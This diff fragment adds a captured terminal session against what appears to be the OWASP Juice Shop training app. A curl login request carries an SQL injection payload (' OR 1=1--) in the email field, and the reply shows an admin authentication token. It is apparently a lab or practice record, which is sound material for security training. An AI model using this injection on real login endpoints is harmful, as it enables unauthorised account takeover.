@@ -1,0 +1,4 @@
+$ curl -s -X POST $URL/rest/user/login -H "Content-Type: application/json" \
+    -d '{"email":"'\'' OR 1=1--","password":"x"}'
+{"authentication":{"token":"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ...","bid":1,"umail":"admin@juice-sh.op"}}
+[HTTP 200]
